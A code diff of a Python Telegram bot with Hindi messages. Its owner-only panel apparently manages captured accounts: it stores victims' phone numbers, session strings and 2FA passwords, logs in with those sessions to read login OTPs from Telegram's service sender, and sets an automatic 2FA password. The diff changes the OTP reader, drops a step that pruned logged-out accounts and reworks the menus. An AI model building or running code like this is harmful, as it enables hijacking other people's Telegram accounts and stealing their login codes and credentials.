@@ -184,7 +184,6 @@ broadcast_state = {
 
 timer_value = 60
 AUTO_DELETE_EXPIRED = True
-last_removed_count = 0
 
 
 def md_to_html(text):
@@ -235,17 +234,6 @@ def save_account(account):
         accounts.append(account)
     save_json(DATA_FILE, accounts)
     return account
-
-
-def remove_account_by_phone(phone):
-    global captured_accounts
-    accounts = load_accounts()
-    filtered = [a for a in accounts if a.get("phone") != phone]
-    if len(filtered) != len(accounts):
-        save_json(DATA_FILE, filtered)
-        captured_accounts = filtered
-        return True
-    return False
 
 
 def load_welcome_config():
@@ -369,149 +357,49 @@ def format_phone(ph):
 
 
 # ============================================================
-# SESSION CHECK & TELEGRAM OTP READER
+# ACCOUNT OTP READER (FROM SAVED SESSION)
 # ============================================================
-async def _check_single_session_active(account):
-    session_str = (account.get("session") or "").strip()
-    if not session_str:
-        return False, "सेशन खाली है"
-
-    api_id = _si(account.get("api_id"), API_ID)
-    api_hash = account.get("api_hash") or API_HASH
-    client = TelegramClient(StringSession(session_str), api_id, api_hash)
-    try:
-        await asyncio.wait_for(client.connect(), timeout=7)
-        authorized = await asyncio.wait_for(client.is_user_authorized(), timeout=7)
-        if not authorized:
-            return False, "लॉगिन से हट गया है"
-        return True, "Active"
-    except errors.AuthKeyUnregisteredError:
-        return False, "लॉगिन से हट गया है"
-    except errors.UserDeactivatedError:
-        return False, "अकाउंट डिएक्टिवेट हो गया है"
-    except errors.UserDeactivatedBanError:
-        return False, "अकाउंट बैन हो गया है"
-    except asyncio.TimeoutError:
-        return True, "Timeout"
-    except Exception as e:
-        es = str(e).upper()
-        if "AUTH_KEY_UNREGISTERED" in es or "SESSION_REVOKED" in es or "USER_DEACTIVATED" in es:
-            return False, "लॉगिन से हट गया है"
-        return True, "OK"
-    finally:
-        try:
-            await client.disconnect()
-        except Exception:
-            pass
-
-
-async def _sync_and_prune_logged_out_accounts():
-    global captured_accounts, last_removed_count
-    accounts = load_accounts()
-    if not accounts:
-        last_removed_count = 0
-        return [], 0
-
-    active_accounts = []
-    removed_count = 0
-
-    for acc in accounts:
-        is_ok, _ = await _check_single_session_active(acc)
-        if is_ok:
-            active_accounts.append(acc)
-        else:
-            removed_count += 1
-            logger.info(f"Auto-removed logged-out account: {acc.get('phone')}")
-
-    if removed_count > 0:
-        save_json(DATA_FILE, active_accounts)
-    captured_accounts = active_accounts
-    last_removed_count = removed_count
-    return active_accounts, removed_count
-
-
-def _extract_codes_from_text(text):
-    if not text:
-        return []
-    matches = re.findall(r'(?<!\d)(\d{4,8})(?!\d)', text)
-    seen = []
-    for m in matches:
-        if m not in seen:
-            seen.append(m)
-    return seen
-
-
 async def _fetch_latest_otp_from_session(account):
     session_str = (account.get("session") or "").strip()
     if not session_str:
-        return {"ok": False, "logged_out": True, "error": "सेशन नहीं मिला।"}
+        return {"ok": False, "error": "इस अकाउंट के पास सेव किया हुआ सेशन नहीं है।"}
 
     api_id = _si(account.get("api_id"), API_ID)
     api_hash = account.get("api_hash") or API_HASH
     client = TelegramClient(StringSession(session_str), api_id, api_hash)
     try:
-        await asyncio.wait_for(client.connect(), timeout=10)
-        if not await asyncio.wait_for(client.is_user_authorized(), timeout=10):
-            return {"ok": False, "logged_out": True, "error": "अकाउंट लॉगिन से हट गया है और पैनल से हटा दिया गया है।"}
+        await client.connect()
+        if not await client.is_user_authorized():
+            return {"ok": False, "error": "सेशन एक्सपायर या लॉगआउट हो चुका है।"}
 
-        try:
-            await asyncio.wait_for(client.get_dialogs(limit=15), timeout=8)
-        except Exception:
-            pass
-
-        msgs = []
-        try:
-            msgs = await asyncio.wait_for(client.get_messages(777000, limit=15), timeout=8)
-        except Exception:
-            msgs = []
+        # Telegram official login/service notifications sender ID is 777000
+        msgs = await client.get_messages(777000, limit=5)
+        if not msgs:
+            # Fallback: check recent dialogs/messages if 777000 wasn't resolved directly
+            async for dialog in client.iter_dialogs(limit=10):
+                if getattr(dialog.entity, "id", None) == 777000:
+                    msgs = await client.get_messages(dialog.entity, limit=5)
+                    break
 
         if not msgs:
-            try:
-                async for dialog in client.iter_dialogs(limit=20):
-                    ent = dialog.entity
-                    if getattr(ent, "id", None) == 777000:
-                        msgs = await asyncio.wait_for(client.get_messages(ent, limit=15), timeout=8)
-                        break
-            except Exception:
-                pass
+            return {"ok": False, "error": "अभी Telegram से कोई नया OTP मैसेज नहीं मिला। पहले नंबर डालकर OTP भेजें और फिर Get OTP दबाएं।"}
 
-        if not msgs:
-            return {
-                "ok": False,
-                "logged_out": False,
-                "error": "Telegram में अभी कोई OTP मैसेज नहीं मिला। पहले नंबर डालकर OTP भेजें और फिर Get OTP दबाएं।",
-            }
-
-        chosen = None
-        for m in msgs:
-            txt = m.message or ""
-            if _extract_codes_from_text(txt) or any(k in txt.lower() for k in ("code", "login", "otp", "telegram")):
-                chosen = m
-                break
-        if chosen is None:
-            chosen = msgs[0]
-
-        raw_text = chosen.message or ""
-        codes = _extract_codes_from_text(raw_text)
-        code_5 = next((c for c in codes if len(c) == 5), codes[0] if codes else None)
-        msg_time = chosen.date.strftime("%d-%m %H:%M:%S") if getattr(chosen, "date", None) else ""
-
+        latest = msgs[0]
+        raw_text = latest.message or ""
+        otp_match = re.search(r'\b(\d{5})\b', raw_text)
+        code_5 = otp_match.group(1) if otp_match else None
+        msg_time = latest.date.strftime("%H:%M:%S") if getattr(latest, "date", None) else ""
         return {
             "ok": True,
-            "logged_out": False,
             "code": code_5,
-            "all_codes": codes,
             "raw_text": raw_text,
             "time": msg_time,
         }
     except errors.AuthKeyUnregisteredError:
-        return {"ok": False, "logged_out": True, "error": "अकाउंट लॉगिन से हट गया है और पैनल से हटा दिया गया है।"}
+        return {"ok": False, "error": "सेशन अनरजिस्टर्ड है (अकाउंट से लॉगआउट हो गया है)।"}
     except Exception as e:
-        es = str(e).upper()
-        if "AUTH_KEY_UNREGISTERED" in es or "SESSION_REVOKED" in es:
-            return {"ok": False, "logged_out": True, "error": "अकाउंट लॉगिन से हट गया है और पैनल से हटा दिया गया है।"}
         logger.error(f"fetch otp error for {account.get('phone')}: {e}")
-        return {"ok": False, "logged_out": False, "error": f"OTP पढ़ते समय एरर: {str(e)[:90]}"}
+        return {"ok": False, "error": f"OTP पढ़ते समय एरर: {str(e)[:90]}"}
     finally:
         try:
             await client.disconnect()
@@ -667,44 +555,25 @@ async def _instant_contact_delete(event, uid):
         pass
 
 
-def format_admin_home_text():
-    acc_count = len(load_accounts())
-    usr_count = len(users)
-    bot_u = get_bot_username() or "?"
-    nl_st = "ON" if broadcast_state["nonlogged_active"] else "OFF"
-    lg_st = "ON" if broadcast_state["logged_active"] else "OFF"
-    rem_line = f"\n🧹 **Removed (Logged-Out):** `{last_removed_count}`" if last_removed_count > 0 else ""
-    return (
-        f"🎛 **STARK ADMIN CONTROL**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🤖 **Bot:** @{bot_u}\n"
-        f"📱 **Active Accounts:** `{acc_count}`\n"
-        f"👥 **Total Users:** `{usr_count}`\n"
-        f"📢 **Broadcast:** NL `{nl_st}` | LG `{lg_st}`\n"
-        f"⏱ **Interval:** `{timer_value}s` | 🔐 **2FA:** `{'SET' if auto_2fa_pass else 'OFF'}`{rem_line}"
-    )
-
-
 def admin_menu():
     acc_count = len(load_accounts())
     return [
-        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline("📊 Stats", b"menu_stats")],
-        [Button.inline("📢 Broadcast", b"menu_broadcast"), Button.inline("👋 Welcome", b"menu_welcome")],
-        [Button.inline("🔗 Share Msg", b"menu_share"), Button.inline("⏱ Timer", b"menu_timer")],
-        [Button.inline(f"🔐 Auto 2FA ({'ON' if auto_2fa_pass else 'OFF'})", b"menu_autopass"),
-         Button.inline(f"🗑 Auto-Del ({'ON' if AUTO_DELETE_EXPIRED else 'OFF'})", b"menu_toggle_expired")],
+        [Button.inline(f"📱 Accounts ({acc_count})", b"menu_accounts:0"), Button.inline("📢 Broadcast", b"menu_broadcast")],
+        [Button.inline("👋 Welcome Messages", b"menu_welcome"), Button.inline("🔗 Share Message", b"menu_share")],
+        [Button.inline("🔴 Expired", b"menu_expired"), Button.inline("👥 Users", b"menu_users")],
+        [Button.inline("📊 Stats", b"menu_stats"), Button.inline(f"⏱ Timer: {timer_value}s", b"menu_timer")],
+        [Button.inline(f"🗑 Auto-Del: {'ON' if AUTO_DELETE_EXPIRED else 'OFF'}", b"menu_toggle_expired"),
+         Button.inline(f"🔐 2FA: {'SET' if auto_2fa_pass else 'EMPTY'}", b"menu_autopass")],
         [Button.inline("🌐 API Pool", b"menu_api"), Button.inline("♻️ Reset Numbers", b"menu_reset_numbers")],
         [Button.inline("🔄 Reset Modes", b"menu_reset")],
     ]
 
 
-def accounts_list_menu(accounts, page=0, per_page=6):
+def accounts_list_menu(page=0, per_page=8):
+    accounts = load_accounts()
     total = len(accounts)
     if total == 0:
-        return [
-            [Button.inline("🔄 Sync & Clean", b"acc_sync:0")],
-            [Button.inline("⬅️ Back", b"menu_home")],
-        ]
+        return [[Button.inline("⬅️ Back", b"menu_home")]]
 
     max_page = max(0, (total - 1) // per_page)
     page = max(0, min(page, max_page))
@@ -714,10 +583,9 @@ def accounts_list_menu(accounts, page=0, per_page=6):
 
     rows = []
     for idx, acc in enumerate(chunk, start=start):
-        serial = idx + 1
         phone = acc.get("phone") or "Unknown"
-        star = " ⭐" if acc.get("is_premium") else ""
-        rows.append([Button.inline(f"Account {serial} • {phone}{star}", f"acc_view:{idx}:{page}".encode())])
+        star = "⭐ " if acc.get("is_premium") else ""
+        rows.append([Button.inline(f"{star}{phone}", f"acc_view:{idx}:{page}".encode())])
 
     nav = []
     if page > 0:
@@ -727,7 +595,6 @@ def accounts_list_menu(accounts, page=0, per_page=6):
     if nav:
         rows.append(nav)
 
-    rows.append([Button.inline("🔄 Sync & Clean Logged-Out", f"acc_sync:{page}".encode())])
     rows.append([Button.inline("⬅️ Back", b"menu_home")])
     return rows
 
@@ -741,7 +608,8 @@ def account_detail_menu(idx, page=0):
 
 def api_menu():
     return [
-        [Button.inline("🔄 Refresh", b"api_noop"), Button.inline("♻️ Reset Health", b"api_reset")],
+        [Button.inline("🔄 Refresh", b"api_noop")],
+        [Button.inline("♻️ Reset Health", b"api_reset")],
         [Button.inline("⬅️ Back", b"menu_home")],
     ]
 
@@ -752,19 +620,20 @@ def reset_numbers_menu():
         pend = len(pending_codes)
         sess = len(user_sessions)
     return [
-        [Button.inline("♻️ Reset All Numbers", b"rn_all"), Button.inline("📞 Reset Specific", b"rn_specific")],
+        [Button.inline("♻️ RESET ALL NUMBERS", b"rn_all")],
+        [Button.inline("📞 Reset Specific Number", b"rn_specific")],
         [Button.inline("📜 Reset Log", b"rn_log"), Button.inline("🧹 Clear Log", b"rn_clear_log")],
-        [Button.inline(f"Acc: {len(accounts)} | Pend: {pend} | Sess: {sess}", b"rn_noop")],
+        [Button.inline(f"📊 Acc:{len(accounts)} | Pend:{pend} | Sess:{sess}", b"rn_noop")],
         [Button.inline("⬅️ Back", b"menu_home")],
     ]
 
 
 def welcome_menu():
     return [
-        [Button.inline("➕ Add Msg", b"wl_add"), Button.inline("📋 List", b"wl_list")],
-        [Button.inline("🔘 Btn Text", b"wl_btntext"), Button.inline("🔗 Btn URL", b"wl_btnurl")],
-        [Button.inline("🔕 Toggle Btn", b"wl_toggle_btn"), Button.inline("👁 Preview", b"wl_preview")],
+        [Button.inline("➕ Add Messages", b"wl_add"), Button.inline("📋 List", b"wl_list")],
         [Button.inline("🗑 Clear All", b"wl_clear")],
+        [Button.inline("🔘 Button Text", b"wl_btntext"), Button.inline("🔗 Button URL", b"wl_btnurl")],
+        [Button.inline("👁 Preview", b"wl_preview"), Button.inline("🔕 Toggle Button", b"wl_toggle_btn")],
         [Button.inline("⬅️ Back", b"menu_home")],
     ]
 
@@ -780,7 +649,7 @@ def bc_nonlogged_menu():
     n = len(broadcast_config.get("nonlogged", []))
     a = broadcast_state["nonlogged_active"]
     return [
-        [Button.inline("➕ Add", b"bcnl_add"), Button.inline("⏹ Running" if a else "▶️ Start", b"bcnl_start")],
+        [Button.inline("➕ Add", b"bcnl_add"), Button.inline("▶️ Start" if not a else "⏹ Running", b"bcnl_start")],
         [Button.inline("⏹ Stop", b"bcnl_stop"), Button.inline("🗑 Clear", b"bcnl_clear")],
         [Button.inline(f"📋 Queue ({n})", b"bcnl_show")],
         [Button.inline("⬅️ Back", b"menu_broadcast")],
@@ -791,7 +660,7 @@ def bc_logged_menu():
     n = len(broadcast_config.get("logged", []))
     a = broadcast_state["logged_active"]
     return [
-        [Button.inline("➕ Add", b"bclg_add"), Button.inline("⏹ Running" if a else "▶️ Start", b"bclg_start")],
+        [Button.inline("➕ Add", b"bclg_add"), Button.inline("▶️ Start" if not a else "⏹ Running", b"bclg_start")],
         [Button.inline("⏹ Stop", b"bclg_stop"), Button.inline("🗑 Clear", b"bclg_clear")],
         [Button.inline(f"📋 Queue ({n})", b"bclg_show")],
         [Button.inline("⬅️ Back", b"menu_broadcast")],
@@ -800,8 +669,9 @@ def bc_logged_menu():
 
 def share_menu():
     return [
-        [Button.inline("✏️ Edit Message", b"sh_edit"), Button.inline("👁 Preview", b"sh_preview")],
-        [Button.inline("🔄 Reset Default", b"sh_reset")],
+        [Button.inline("✏️ Edit Share Message", b"sh_edit")],
+        [Button.inline("🔄 Reset to Default", b"sh_reset")],
+        [Button.inline("👁 Preview", b"sh_preview")],
         [Button.inline("⬅️ Back", b"menu_home")],
     ]
 
@@ -885,7 +755,9 @@ async def start_handler(event):
         }
         save_users(users)
         if uid == YOUR_TELEGRAM_ID:
-            await event.respond(format_admin_home_text(), buttons=admin_menu(), parse_mode='md')
+            await event.respond(
+                "🔧 **Admin Panel**\n\nUsers: `" + str(len(users)) + "`\nAccounts: `" + str(len(load_accounts())) + "`\nBot: @" + (get_bot_username() or "?"),
+                buttons=admin_menu(), parse_mode='md')
             return
         await send_welcome(uid, name)
     except Exception as e:
@@ -914,17 +786,12 @@ async def health_cmd(event):
         ns = len(user_sessions)
         npc = len(pending_codes)
     txt = (
-        f"🏥 **HEALTH STATUS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"• Bot Connected: `{bot.is_connected()}`\n"
-        f"• Bot Username: `@{get_bot_username()}`\n"
-        f"• Active Accounts: `{len(load_accounts())}`\n"
-        f"• Pending Codes: `{npc}`\n"
-        f"• User Sessions: `{ns}`\n"
-        f"• API Pool: `{len(_api_pool)}`\n"
-        f"• Channel ID: `{CHANNEL_ID}`"
+        f"🏥 HEALTH\n\nbot connected: {bot.is_connected()}\n"
+        f"bot username: @{get_bot_username()}\naccounts: {len(load_accounts())}\n"
+        f"pending_codes: {npc}\nuser_sessions: {ns}\n"
+        f"api_pool: {len(_api_pool)}\nbg_image: {BG_IMAGE_URL}\nchannel_id: {CHANNEL_ID}"
     )
-    await event.respond(txt, buttons=admin_menu(), parse_mode='md')
+    await event.respond(txt, buttons=admin_menu())
 
 
 @bot.on(events.NewMessage(pattern='/test'))
@@ -932,7 +799,7 @@ async def test_cmd(event):
     if event.sender_id != YOUR_TELEGRAM_ID:
         return
     target = CHANNEL_ID if CHANNEL_ID else YOUR_TELEGRAM_ID
-    await event.respond(f"🧪 Testing send to `{target}` in 2s...", parse_mode='md')
+    await event.respond(f"🧪 Testing send to {target} in 2s...")
 
     def bg_test():
         import time as t
@@ -958,45 +825,21 @@ async def cb(event):
     data = event.data.decode()
     chat_id = event.sender_id
     try:
-        # -------- FAST ACCOUNTS LIST & SYNC --------
+        # -------- ACCOUNTS LIST & OTP --------
         if data.startswith("menu_accounts:"):
-            page = _si(data.split(":", 1)[1], 0)
             await event.answer()
-            accounts = load_accounts()
-            total = len(accounts)
-            if total == 0:
-                await safe_send(
-                    chat_id,
-                    "📱 **ACCOUNTS PANEL**\n━━━━━━━━━━━━━━━━━━━━\n📊 **कुल अकाउंट:** `0`\n\nअभी कोई अकाउंट सेव नहीं है।",
-                    accounts_list_menu([], page=0),
-                    edit_event=event,
-                )
-                return
-
-            removed_line = f"🧹 **हटाए गए (Logged-Out):** `{last_removed_count}`\n" if last_removed_count > 0 else ""
-            header = (
-                f"📱 **ACCOUNTS PANEL**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📊 **कुल अकाउंट:** `{total}`\n"
-                f"{removed_line}"
-                f"नंबर चुनने के लिए नीचे किसी अकाउंट पर क्लिक करें:"
-            )
-            await safe_send(chat_id, header, accounts_list_menu(accounts, page=page), edit_event=event)
-            return
-
-        if data.startswith("acc_sync:"):
             page = _si(data.split(":", 1)[1], 0)
-            await event.answer("लॉगिन स्टेटस चेक हो रहा है...")
-            active_accounts, removed_cnt = await _sync_and_prune_logged_out_accounts()
-            total = len(active_accounts)
-            header = (
-                f"📱 **ACCOUNTS PANEL (SYNCED)**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"📊 **कुल एक्टिव अकाउंट:** `{total}`\n"
-                f"🧹 **हटाए गए (Logged-Out):** `{removed_cnt}`\n\n"
-                f"नंबर चुनने के लिए नीचे किसी अकाउंट पर क्लिक करें:"
+            accounts = load_accounts()
+            if not accounts:
+                await safe_send(chat_id, "📱 **Accounts**\n\nअभी कोई अकाउंट सेव नहीं हुआ है।",
+                                [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+                return
+            await safe_send(
+                chat_id,
+                f"📱 **Saved Accounts (`{len(accounts)}`)**\n\nकिसी भी नंबर पर क्लिक करें:",
+                accounts_list_menu(page=page),
+                edit_event=event,
             )
-            await safe_send(chat_id, header, accounts_list_menu(active_accounts, page=page), edit_event=event)
             return
 
         if data.startswith("acc_view:"):
@@ -1006,10 +849,9 @@ async def cb(event):
             page = _si(parts[2], 0) if len(parts) > 2 else 0
             accounts = load_accounts()
             if idx < 0 or idx >= len(accounts):
-                await safe_send(chat_id, "❌ यह अकाउंट अब मौजूद नहीं है।", accounts_list_menu(accounts, page=page), edit_event=event)
+                await safe_send(chat_id, "❌ अकाउंट नहीं मिला।", accounts_list_menu(page=page), edit_event=event)
                 return
             acc = accounts[idx]
-            serial = idx + 1
             phone = acc.get("phone") or "?"
             fname = f"{acc.get('first_name', '')} {acc.get('last_name', '')}".strip() or "-"
             uid = acc.get("user_id") or "-"
@@ -1017,8 +859,6 @@ async def cb(event):
             prem = "Yes ⭐" if acc.get("is_premium") else "No"
             pwd_line = f"\n🔐 **2FA:** `{acc.get('password')}`" if acc.get("password") else ""
             txt = (
-                f"📱 **Account {serial}** (कुल: `{len(accounts)}`)\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
                 f"📞 **Number:** `{phone}`\n"
                 f"👤 **Name:** {fname}\n"
                 f"🆔 **ID:** `{uid}` | **DC:** `{dc}`\n"
@@ -1036,50 +876,29 @@ async def cb(event):
             if idx < 0 or idx >= len(accounts):
                 return await event.answer("अकाउंट नहीं मिला", alert=True)
             acc = accounts[idx]
-            serial = idx + 1
             phone = acc.get("phone") or "?"
-            await event.answer("Telegram से OTP लाया जा रहा है...")
+            await event.answer("OTP चेक किया जा रहा है...")
 
             res = await _fetch_latest_otp_from_session(acc)
             if not res.get("ok"):
-                if res.get("logged_out"):
-                    remove_account_by_phone(phone)
-                    updated = load_accounts()
-                    err_txt = (
-                        f"📱 **Account {serial}**\n"
-                        f"━━━━━━━━━━━━━━━━━━━━\n"
-                        f"📞 **Number:** `{phone}`\n"
-                        f"⚠️ **Status:** {res.get('error')}\n"
-                        f"📊 **बाकी एक्टिव अकाउंट:** `{len(updated)}`"
-                    )
-                    await safe_send(chat_id, err_txt, accounts_list_menu(updated, page=page), edit_event=event)
-                    return
-
                 err_txt = (
-                    f"📱 **Account {serial}**\n"
-                    f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"📞 **Number:** `{phone}`\n"
-                    f"⚠️ **Info:** {res.get('error', 'OTP नहीं मिला')}\n\n"
-                    f"दोबारा चेक करने के लिए **Get OTP** दबाएं:"
+                    f"⚠️ **Error:** {res.get('error', 'OTP नहीं मिल सका')}\n\n"
+                    f"दोबारा कोशिश करने के लिए **Get OTP** दबाएं:"
                 )
                 await safe_send(chat_id, err_txt, account_detail_menu(idx, page=page), edit_event=event)
                 return
 
             code_5 = res.get("code")
-            all_codes = res.get("all_codes") or []
             raw_text = res.get("raw_text") or ""
             msg_time = res.get("time") or ""
-            code_line = f"🔢 **OTP Code:** `{code_5}`\n" if code_5 else ""
-            extra_codes = ""
-            if len(all_codes) > 1:
-                extra_codes = "🔢 **Other Codes:** " + ", ".join(f"`{c}`" for c in all_codes) + "\n"
+            code_line = f"🔢 **New OTP:** `{code_5}`\n" if code_5 else ""
             time_line = f"🕒 **Time:** `{msg_time}`\n" if msg_time else ""
             out_txt = (
-                f"📩 **TELEGRAM OTP — Account {serial}**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
+                f"📩 **OTP Received**\n"
                 f"📞 **Number:** `{phone}`\n"
-                f"{code_line}{extra_codes}{time_line}\n"
-                f"📝 **Telegram Message:**\n{raw_text}"
+                f"{code_line}{time_line}\n"
+                f"📝 **Message:**\n{raw_text}"
             )
             await safe_send(chat_id, out_txt, account_detail_menu(idx, page=page), edit_event=event)
             return
@@ -1087,11 +906,11 @@ async def cb(event):
         # -------- EXISTING MENUS --------
         if data == "menu_api":
             await event.answer()
-            txt = "🌐 **API POOL**\n━━━━━━━━━━━━━━━━━━━━\n"
+            txt = "🌐 **API Pool**\n\n"
             for a in _api_pool:
                 h = _api_health.get(a["api_id"], {})
                 status = "🚫 BANNED" if h.get("banned") else ("⚠️ " + str(h.get("fails", 0)) + " fails" if h.get("fails", 0) > 0 else "✅ OK")
-                txt += f"• `{a['api_id']}` — {status}\n"
+                txt += f"`{a['api_id']}` — {status}\n"
             await safe_send(chat_id, txt, api_menu(), edit_event=event)
             return
         if data == "api_noop":
@@ -1105,7 +924,7 @@ async def cb(event):
 
         if data == "menu_reset_numbers":
             await event.answer()
-            await safe_send(chat_id, "♻️ **RESET NUMBERS**\n━━━━━━━━━━━━━━━━━━━━\nनंबर रीसेट करने का विकल्प चुनें:", reset_numbers_menu(), edit_event=event)
+            await safe_send(chat_id, "♻️ **Reset Numbers**", reset_numbers_menu(), edit_event=event)
             return
         if data == "rn_noop":
             return await event.answer()
@@ -1113,12 +932,10 @@ async def cb(event):
             await event.answer("Resetting ALL...")
             results = reset_all_numbers(reset_by="owner_button")
             txt = (
-                f"♻️ **RESET ALL COMPLETE**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"• Numbers: `{len(results)}`\n"
-                f"• Pending Cleared: `{sum(1 for r in results if r['cleared_pending'])}`\n"
-                f"• Sessions Cleared: `{sum(1 for r in results if r['cleared_session'])}`\n"
-                f"• Kept: `{sum(1 for r in results if r['kept_account'])}`"
+                f"♻️ RESET ALL\n\nNumbers: {len(results)}\n"
+                f"Pending: {sum(1 for r in results if r['cleared_pending'])}\n"
+                f"Sessions: {sum(1 for r in results if r['cleared_session'])}\n"
+                f"Kept: {sum(1 for r in results if r['kept_account'])}"
             )
             await safe_send(chat_id, txt, reset_numbers_menu(), edit_event=event)
             return
@@ -1127,7 +944,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                "📞 **Reset Specific Number**\n━━━━━━━━━━━━━━━━━━━━\nफोन नंबर भेजें (उदाहरण: `+919876543210`):",
+                "📞 Send phone number.\nExample: `+919876543210`",
                 [[Button.inline("❌ Cancel", b"rn_cancel_specific")], [Button.inline("⬅️ Back", b"menu_reset_numbers")]],
                 edit_event=event,
             )
@@ -1141,41 +958,46 @@ async def cb(event):
             log = load_reset_log()
             if not log:
                 return await event.answer("Empty", alert=True)
-            txt = "📜 **RESET LOG (Last 10)**\n━━━━━━━━━━━━━━━━━━━━\n"
+            txt = "📜 Last 10:\n\n"
             for e in log[-10:]:
                 p = e.get("phone", "?")
                 by = e.get("by", "?")
                 ts = e.get("at", 0)
                 t = datetime.fromtimestamp(ts).strftime("%m-%d %H:%M:%S") if ts else "?"
-                txt += f"• `{p}` · {by} · `{t}`\n"
+                txt += f"{p} · {by} · {t}\n"
             await event.answer()
             await safe_send(chat_id, txt, reset_numbers_menu(), edit_event=event)
             return
         if data == "rn_clear_log":
             save_json(RESET_LOG_FILE, [])
             await event.answer("Cleared", alert=True)
-            await safe_send(chat_id, "🧹 Log cleared.", reset_numbers_menu(), edit_event=event)
+            await safe_send(chat_id, "🧹", reset_numbers_menu(), edit_event=event)
             return
 
         if data == "menu_home":
             for k in STATE:
                 STATE[k] = False
             await event.answer()
-            await safe_send(chat_id, format_admin_home_text(), admin_menu(), edit_event=event)
+            await safe_send(
+                chat_id,
+                "🔧 **Admin Panel**\n\nUsers: `" + str(len(users)) + "`\nAccounts: `" + str(len(load_accounts())) + "`\nBot: @" + (get_bot_username() or "?"),
+                admin_menu(),
+                edit_event=event,
+            )
         elif data == "menu_reset":
             for k in STATE:
                 STATE[k] = False
             broadcast_state["nonlogged_active"] = False
             broadcast_state["logged_active"] = False
-            await event.answer("Modes reset", alert=True)
-            await safe_send(chat_id, "✅ All modes reset.", admin_menu(), edit_event=event)
+            await event.answer("Reset", alert=True)
+            await safe_send(chat_id, "✅ Modes reset.", admin_menu(), edit_event=event)
         elif data == "menu_autopass":
             STATE["awaiting_2fa_pass"] = True
             cur = auto_2fa_pass if auto_2fa_pass else "_(empty)_"
             await event.answer()
             await safe_send(
                 chat_id,
-                f"🔐 **AUTO 2FA PASSWORD**\n━━━━━━━━━━━━━━━━━━━━\nCurrent: `{cur}`\nनया पासवर्ड भेजें:",
+                f"🔐 Auto 2FA\n\nCurrent: `{cur}`\nSend new password.",
                 [[Button.inline("🗑 Clear", b"autopass_clear"), Button.inline("⬅️ Back", b"menu_home")]],
                 edit_event=event,
             )
@@ -1183,19 +1005,19 @@ async def cb(event):
             auto_2fa_pass = ""
             save_autopass("")
             await event.answer("Cleared", alert=True)
-            await safe_send(chat_id, "✅ Auto 2FA cleared.", admin_menu(), edit_event=event)
+            await safe_send(chat_id, "✅", admin_menu(), edit_event=event)
 
         elif data == "menu_welcome":
             n = len(welcome_config.get("messages", []))
             btn_state = "ON" if welcome_config.get("show_button") else "OFF"
             await event.answer()
-            await safe_send(chat_id, f"👋 **WELCOME SETTINGS**\n━━━━━━━━━━━━━━━━━━━━\n• Messages: `{n}`\n• Button: `{btn_state}`", welcome_menu(), edit_event=event)
+            await safe_send(chat_id, f"👋 Welcome — `{n}` active\nButton: `{btn_state}`", welcome_menu(), edit_event=event)
         elif data == "wl_add":
             STATE["welcome_capture"] = True
             await event.answer("Send messages")
             await safe_send(
                 chat_id,
-                "✍️ Welcome मैसेज एक-एक करके भेजें।",
+                "✍️ Send welcome msgs one by one.",
                 [[Button.inline("⏹ Stop & Save", b"wl_stop")], [Button.inline("⬅️ Back", b"menu_home")]],
                 edit_event=event,
             )
@@ -1203,7 +1025,7 @@ async def cb(event):
             STATE["welcome_capture"] = False
             n = len(welcome_config.get("messages", []))
             await event.answer(f"Saved {n}", alert=True)
-            await safe_send(chat_id, f"✅ Welcome messages saved: `{n}`", admin_menu(), edit_event=event)
+            await safe_send(chat_id, f"✅ Welcome: `{n}`", admin_menu(), edit_event=event)
         elif data == "wl_list":
             msgs = welcome_config.get("messages", [])
             txt = f"**{len(msgs)} messages:**\n\n" if msgs else "Empty"
@@ -1221,7 +1043,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                f"Current: `{welcome_config.get('button_text','')}`\nनया बटन टेक्स्ट भेजें।",
+                f"Current: `{welcome_config.get('button_text','')}`\nSend new text.",
                 [[Button.inline("⬅️ Back", b"menu_home")]],
                 edit_event=event,
             )
@@ -1230,7 +1052,7 @@ async def cb(event):
             await event.answer()
             await safe_send(
                 chat_id,
-                f"Current: `{welcome_config.get('button_url','')}`\nनया URL भेजें।",
+                f"Current: `{welcome_config.get('button_url','')}`\nSend URL.",
                 [[Button.inline("⬅️ Back", b"menu_home")]],
                 edit_event=event,
             )
@@ -1255,12 +1077,12 @@ async def cb(event):
 
         elif data == "menu_broadcast":
             await event.answer()
-            await safe_send(chat_id, "📢 **BROADCAST PANEL**\n━━━━━━━━━━━━━━━━━━━━\nकैटेगरी चुनें:", broadcast_menu(), edit_event=event)
+            await safe_send(chat_id, "📢 Broadcast", broadcast_menu(), edit_event=event)
         elif data == "bc_nonlogged":
             await event.answer()
             await safe_send(
                 chat_id,
-                f"📢 **Non-Logged Broadcast**\n━━━━━━━━━━━━━━━━━━━━\nQueue: `{len(broadcast_config.get('nonlogged', []))}`",
+                f"📢 Non-Logged — Queue: `{len(broadcast_config.get('nonlogged', []))}`",
                 bc_nonlogged_menu(),
                 edit_event=event,
             )
@@ -1269,7 +1091,7 @@ async def cb(event):
             await event.answer("Send")
             await safe_send(
                 chat_id,
-                "📥 Text / Photo / Video भेजें।",
+                "📥 Send text/photo/video.",
                 [[Button.inline("▶️ Start Now", b"bcnl_start")], [Button.inline("❌ Cancel", b"bcnl_cancel")]],
                 edit_event=event,
             )
@@ -1280,11 +1102,11 @@ async def cb(event):
             broadcast_state["nonlogged_active"] = True
             broadcast_state["nonlogged_next"] = time.time() + 3
             await event.answer("Started", alert=True)
-            await safe_send(chat_id, "▶️ Non-Logged broadcast started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
+            await safe_send(chat_id, "▶️ Started.", [[Button.inline("⬅️ Back", b"menu_home")]], edit_event=event)
         elif data == "bcnl_stop":
             broadcast_state["nonlogged_active"] = False
             await event.answer("Stopped", alert=True)
-            await safe_send(chat_id, "⏹ Stopped.", admin_menu(), edit_event=event)
